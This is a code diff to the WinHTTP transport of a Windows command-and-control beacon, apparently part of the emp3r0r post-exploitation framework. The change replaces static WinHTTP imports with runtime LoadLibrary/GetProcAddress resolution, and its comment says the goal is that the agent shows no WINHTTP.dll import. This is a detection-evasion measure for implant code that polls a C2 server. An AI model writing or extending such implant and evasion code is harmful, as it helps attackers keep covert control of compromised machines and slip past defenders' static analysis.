@@ -2,8 +2,9 @@
  * transport_winhttp.c — HTTP-poll transport over native Windows WinHTTP.
  *
  * WinHTTP owns the HTTP/1.1 exchange, TLS validation (the Windows certificate
- * store), redirects, and proxy selection. This keeps the Windows beacon free
- * of a runtime libcurl or libssl dependency. Select with TRANSPORT=winhttp.
+ * store), redirects, and proxy selection. The DLL and every entry point are
+ * resolved at runtime, so the agent has no static WINHTTP.dll import. Select
+ * with TRANSPORT=winhttp.
  */
 
 #define WIN32_LEAN_AND_MEAN
@@ -17,9 +18,80 @@
 #include <stdlib.h>
 #include <string.h>
 
-#define WINHTTP_TRACE(...)                                                     \
+typedef HINTERNET(WINAPI *winhttp_open_fn)(LPCWSTR, DWORD, LPCWSTR, LPCWSTR,
+                                           DWORD);
+typedef HINTERNET(WINAPI *winhttp_connect_fn)(HINTERNET, LPCWSTR, INTERNET_PORT,
+                                              DWORD);
+typedef HINTERNET(WINAPI *winhttp_open_request_fn)(HINTERNET, LPCWSTR, LPCWSTR,
+                                                   LPCWSTR, LPCWSTR, LPCWSTR *,
+                                                   DWORD);
+typedef BOOL(WINAPI *winhttp_add_request_headers_fn)(HINTERNET, LPCWSTR, DWORD,
+                                                     DWORD);
+typedef BOOL(WINAPI *winhttp_send_request_fn)(HINTERNET, LPCWSTR, DWORD, LPVOID,
+                                              DWORD, DWORD, DWORD_PTR);
+typedef BOOL(WINAPI *winhttp_receive_response_fn)(HINTERNET, LPVOID);
+typedef BOOL(WINAPI *winhttp_query_headers_fn)(HINTERNET, DWORD, LPCWSTR,
+                                               LPVOID, LPDWORD, LPDWORD);
+typedef BOOL(WINAPI *winhttp_read_data_fn)(HINTERNET, LPVOID, DWORD, LPDWORD);
+typedef BOOL(WINAPI *winhttp_set_timeouts_fn)(HINTERNET, int, int, int, int);
+typedef BOOL(WINAPI *winhttp_close_handle_fn)(HINTERNET);
+typedef BOOL(WINAPI *winhttp_crack_url_fn)(LPCWSTR, DWORD, DWORD,
+                                           LPURL_COMPONENTS);
+
+typedef struct {
+  HMODULE module;
+  winhttp_open_fn open;
+  winhttp_connect_fn connect;
+  winhttp_open_request_fn open_request;
+  winhttp_add_request_headers_fn add_request_headers;
+  winhttp_send_request_fn send_request;
+  winhttp_receive_response_fn receive_response;
+  winhttp_query_headers_fn query_headers;
+  winhttp_read_data_fn read_data;
+  winhttp_set_timeouts_fn set_timeouts;
+  winhttp_close_handle_fn close_handle;
+  winhttp_crack_url_fn crack_url;
+} winhttp_api;
+
+static int winhttp_load(winhttp_api *api) {
+  if (api == NULL)
+    return -1;
+  memset(api, 0, sizeof(*api));
+  api->module = LoadLibraryA("winhttp.dll");
+  if (api->module == NULL)
+    return -1;
+
+#define LOAD_WINHTTP(field, name)                                              \
   do {                                                                         \
+    api->field = (void *)GetProcAddress(api->module, name);                    \
+    if (api->field == NULL)                                                    \
+      goto fail;                                                               \
   } while (0)
+
+  LOAD_WINHTTP(open, "WinHttpOpen");
+  LOAD_WINHTTP(connect, "WinHttpConnect");
+  LOAD_WINHTTP(open_request, "WinHttpOpenRequest");
+  LOAD_WINHTTP(add_request_headers, "WinHttpAddRequestHeaders");
+  LOAD_WINHTTP(send_request, "WinHttpSendRequest");
+  LOAD_WINHTTP(receive_response, "WinHttpReceiveResponse");
+  LOAD_WINHTTP(query_headers, "WinHttpQueryHeaders");
+  LOAD_WINHTTP(read_data, "WinHttpReadData");
+  LOAD_WINHTTP(set_timeouts, "WinHttpSetTimeouts");
+  LOAD_WINHTTP(close_handle, "WinHttpCloseHandle");
+  LOAD_WINHTTP(crack_url, "WinHttpCrackUrl");
+  return 0;
+
+fail:
+  FreeLibrary(api->module);
+  memset(api, 0, sizeof(*api));
+  return -1;
+}
+
+static void winhttp_free(winhttp_api *api) {
+  if (api->module != NULL)
+    FreeLibrary(api->module);
+  memset(api, 0, sizeof(*api));
+}
 
 static wchar_t *utf8_to_wide(const char *s) {
   if (s == NULL)
@@ -64,16 +136,16 @@ static wchar_t *build_headers(const char *const *headers, size_t count) {
   return wide;
 }
 
-static c2_status crack_url(const wchar_t *url, wchar_t *host, size_t host_cap,
-                           wchar_t *path, size_t path_cap, INTERNET_PORT *port,
-                           int *secure) {
+static c2_status crack_url(const winhttp_api *api, const wchar_t *url,
+                           wchar_t *host, size_t host_cap, wchar_t *path,
+                           size_t path_cap, INTERNET_PORT *port, int *secure) {
   URL_COMPONENTS probe;
   memset(&probe, 0, sizeof(probe));
   probe.dwStructSize = sizeof(probe);
   probe.dwHostNameLength = (DWORD)-1;
   probe.dwUrlPathLength = (DWORD)-1;
   probe.dwExtraInfoLength = (DWORD)-1;
-  if (!WinHttpCrackUrl(url, 0, 0, &probe))
+  if (!api->crack_url(url, 0, 0, &probe))
     return C2_ERR_UNSUPPORTED;
 
   DWORD host_len = probe.dwHostNameLength;
@@ -88,7 +160,7 @@ static c2_status crack_url(const wchar_t *url, wchar_t *host, size_t host_cap,
   uc.dwHostNameLength = (DWORD)host_cap;
   uc.lpszUrlPath = path;
   uc.dwUrlPathLength = (DWORD)path_cap;
-  if (!WinHttpCrackUrl(url, 0, 0, &uc))
+  if (!api->crack_url(url, 0, 0, &uc))
     return C2_ERR_UNSUPPORTED;
 
   if (uc.nScheme == INTERNET_SCHEME_HTTPS)
@@ -112,87 +184,99 @@ c2_status hp_http_perform(const hp_http_request *req) {
   *req->resp_len = 0;
   *req->status = 0;
 
+  winhttp_api api;
+  if (winhttp_load(&api) != 0)
+    return C2_ERR_UNSUPPORTED;
+
   wchar_t *url = utf8_to_wide(req->url);
   wchar_t *method = utf8_to_wide(req->method);
   if (url == NULL || method == NULL) {
     free(url);
     free(method);
+    winhttp_free(&api);
     return C2_ERR_NOMEM;
   }
 
   wchar_t host[256], path[4096];
   INTERNET_PORT port = 0;
   int secure = 0;
-  c2_status st = crack_url(url, host, sizeof(host) / sizeof(host[0]), path,
-                           sizeof(path) / sizeof(path[0]), &port, &secure);
+  c2_status st =
+      crack_url(&api, url, host, sizeof(host) / sizeof(host[0]), path,
+                sizeof(path) / sizeof(path[0]), &port, &secure);
   free(url);
   if (st != C2_OK) {
     free(method);
+    winhttp_free(&api);
     return st;
   }
 
   HINTERNET session =
-      WinHttpOpen(L"emp3r0r/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-                  WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+      api.open(L"emp3r0r/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+               WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
   if (session == NULL) {
     free(method);
+    winhttp_free(&api);
     return C2_ERR_IO;
   }
   int timeout_ms = req->timeout_s > 0 ? (int)(req->timeout_s * 1000) : 30000;
   if (timeout_ms < 1000)
     timeout_ms = 1000;
-  (void)WinHttpSetTimeouts(session, timeout_ms, timeout_ms, timeout_ms,
-                           timeout_ms);
+  (void)api.set_timeouts(session, timeout_ms, timeout_ms, timeout_ms,
+                         timeout_ms);
 
-  HINTERNET connect = WinHttpConnect(session, host, port, 0);
+  HINTERNET connect = api.connect(session, host, port, 0);
   if (connect == NULL) {
-    WinHttpCloseHandle(session);
+    api.close_handle(session);
     free(method);
+    winhttp_free(&api);
     return C2_ERR_IO;
   }
 
   DWORD flags = secure ? WINHTTP_FLAG_SECURE : 0;
   HINTERNET request =
-      WinHttpOpenRequest(connect, method, path, NULL, WINHTTP_NO_REFERER,
-                         WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+      api.open_request(connect, method, path, NULL, WINHTTP_NO_REFERER,
+                       WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
   if (request == NULL) {
-    WinHttpCloseHandle(connect);
-    WinHttpCloseHandle(session);
+    api.close_handle(connect);
+    api.close_handle(session);
     free(method);
+    winhttp_free(&api);
     return C2_ERR_IO;
   }
   free(method);
 
   wchar_t *headers = build_headers(req->headers, req->header_count);
   if (headers != NULL && headers[0] != L'\0') {
-    (void)WinHttpAddRequestHeaders(request, headers, (DWORD)-1L,
-                                   WINHTTP_ADDREQ_FLAG_ADD |
-                                       WINHTTP_ADDREQ_FLAG_REPLACE);
+    (void)api.add_request_headers(request, headers, (DWORD)-1L,
+                                  WINHTTP_ADDREQ_FLAG_ADD |
+                                      WINHTTP_ADDREQ_FLAG_REPLACE);
   }
   free(headers);
 
-  BOOL ok = WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
-                               req->body_len != 0 ? (LPVOID)req->body
-                                                  : WINHTTP_NO_REQUEST_DATA,
-                               (DWORD)req->body_len, (DWORD)req->body_len, 0);
+  BOOL ok = api.send_request(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                             req->body_len != 0 ? (LPVOID)req->body
+                                                : WINHTTP_NO_REQUEST_DATA,
+                             (DWORD)req->body_len, (DWORD)req->body_len, 0);
   if (ok)
-    ok = WinHttpReceiveResponse(request, NULL);
+    ok = api.receive_response(request, NULL);
   if (!ok) {
-    WinHttpCloseHandle(request);
-    WinHttpCloseHandle(connect);
-    WinHttpCloseHandle(session);
+    api.close_handle(request);
+    api.close_handle(connect);
+    api.close_handle(session);
+    winhttp_free(&api);
     return C2_ERR_IO;
   }
 
   DWORD status = 0;
   DWORD status_len = sizeof(status);
-  if (!WinHttpQueryHeaders(
-          request, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
-          WINHTTP_HEADER_NAME_BY_INDEX, &status, &status_len,
-          WINHTTP_NO_HEADER_INDEX)) {
-    WinHttpCloseHandle(request);
-    WinHttpCloseHandle(connect);
-    WinHttpCloseHandle(session);
+  if (!api.query_headers(request,
+                         WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                         WINHTTP_HEADER_NAME_BY_INDEX, &status, &status_len,
+                         WINHTTP_NO_HEADER_INDEX)) {
+    api.close_handle(request);
+    api.close_handle(connect);
+    api.close_handle(session);
+    winhttp_free(&api);
     return C2_ERR_IO;
   }
   *req->status = (long)status;
@@ -201,8 +285,8 @@ c2_status hp_http_perform(const hp_http_request *req) {
   c2_status read_status = C2_OK;
   for (;;) {
     DWORD got = 0;
-    if (!WinHttpReadData(request, req->resp + used,
-                         (DWORD)(req->resp_cap - used), &got)) {
+    if (!api.read_data(request, req->resp + used, (DWORD)(req->resp_cap - used),
+                       &got)) {
       read_status = C2_ERR_IO;
       break;
     }
@@ -218,9 +302,10 @@ c2_status hp_http_perform(const hp_http_request *req) {
   }
   *req->resp_len = used;
 
-  WinHttpCloseHandle(request);
-  WinHttpCloseHandle(connect);
-  WinHttpCloseHandle(session);
+  api.close_handle(request);
+  api.close_handle(connect);
+  api.close_handle(session);
+  winhttp_free(&api);
   return read_status;
 }
 
